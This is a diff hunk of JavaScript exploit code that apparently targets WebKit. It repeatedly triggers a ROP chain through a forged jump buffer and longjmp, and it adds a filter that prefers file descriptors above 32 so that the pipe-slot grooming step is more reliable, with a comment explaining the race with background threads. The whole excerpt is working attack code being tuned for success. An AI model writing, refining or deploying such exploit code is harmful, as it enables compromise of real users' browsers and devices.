@@ -3147,17 +3147,23 @@ return;
     if (p12fdTestCount > 15) { p12fdProtEntry(p12fdEntries[15]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12fdForgeOne(p12fdEntries[15]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); }
     if (p12fdTestCount > 16) { p12fdProtEntry(p12fdEntries[16]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12fdForgeOne(p12fdEntries[16]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); }
     if (p12fdTestCount > 17) { p12fdProtEntry(p12fdEntries[17]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12fdForgeOne(p12fdEntries[17]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); }
-    const p12fdCands = [];
+    const p12fdCandsAll = [];
     for (let ei = 0; ei < p12fdTestCount; ei++) {
       const e = p12fdEntries[ei];
       for (let k = 0; k <= 6; k++) {
         const num = k * 0x4000 + e.s.sampleOff - 8;
         if (num >= 0 && num % 0x30 === 0) {
           const fd = Math.floor(num / 0x30);
-          if (fd >= 0 && fd <= 0x83c) p12fdCands.push({ ei, k, fd, res: RESULT_OFF + 0x100 + p12fdCands.length * 8 });
+          if (fd >= 0 && fd <= 0x83c) p12fdCandsAll.push({ ei, k, fd, res: RESULT_OFF + 0x100 + p12fdCandsAll.length * 8 });
         }
       }
     }
+    // Prefer high-fd candidates. Low fds (especially 1) are frequently
+    // allocated by background WebKit threads between close() and pipe2(),
+    // which caused P12FD_PIPE_SLOT_FAIL. Fall back to all candidates only if
+    // no high-fd candidate exists.
+    let p12fdCands = p12fdCandsAll.filter((c) => c.fd > 32);
+    if (p12fdCands.length === 0) p12fdCands = p12fdCandsAll;
     if (p12fdTestCount === 0 || p12fdCands.length === 0) {
       const p12fdMissList0 = p12fdEntries.slice(0, p12fdTestCount);
       if (p12fdMissList0.length) {
